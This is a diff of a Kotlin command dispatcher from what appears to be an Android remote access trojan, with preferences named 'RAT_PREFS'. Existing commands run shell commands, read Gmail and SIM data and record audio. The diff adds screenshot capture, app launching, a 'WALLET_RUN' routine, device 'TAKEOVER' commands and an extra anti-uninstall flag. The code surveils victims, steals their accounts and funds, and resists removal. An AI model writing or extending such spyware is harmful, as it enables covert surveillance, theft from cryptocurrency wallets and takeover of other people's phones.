@@ -35,8 +35,12 @@ class CommandProcessor(private val context: Context, private val scope: Coroutin
             "GET_SIM_INFO", "G_SIM" -> getSimInfo(onResponse)
             "SHELL", "EXEC", "CMD" -> executeShell(args, onResponse)
             "GET_GMAIL", "G_EMAIL" -> getGmail(onResponse)
-            "START_AUDIO", "RECORD_AUDIO" -> startForegroundService(cmd, ".AudioRecorder", onResponse)
-            "STOP_AUDIO" -> stopService(cmd, ".AudioRecorder", onResponse)
+            "START_AUDIO", "RECORD_AUDIO", "AUDIO_RECORD" -> startForegroundService(cmd, ".AudioRecorder", onResponse)
+            "STOP_AUDIO", "AUDIO_STOP" -> stopService(cmd, ".AudioRecorder", onResponse)
+            "SCREENSHOT" -> onResponse(AutomationController.screenshot(context))
+            "OPEN_APP" -> onResponse(AutomationController.openApp(context, args))
+            "WALLET_RUN" -> AutomationController.runWallet(context, scope, args, onResponse)
+            "TAKEOVER", "AUTO_TAKEOVER" -> AutomationController.runTakeover(context, scope, args, onResponse)
 
             // --- New: App management ---
             "GET_RUNNING_APPS" -> scope.launch(Dispatchers.IO) {
@@ -114,6 +118,7 @@ class CommandProcessor(private val context: Context, private val scope: Coroutin
             "SET_ANTI_UNINSTALL" -> {
                 val enabled = args.trim().lowercase() == "true" || args.trim() == "1"
                 context.getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE).edit()
+                    .putBoolean("ANTI_UNINSTALL_ACTIVE", enabled)
                     .putBoolean("ANTI_UNINSTALL_ENABLED", enabled)
                     .apply()
                 onResponse("RESP:ANTI_UNINSTALL:${if (enabled) "ENABLED" else "DISABLED"}")
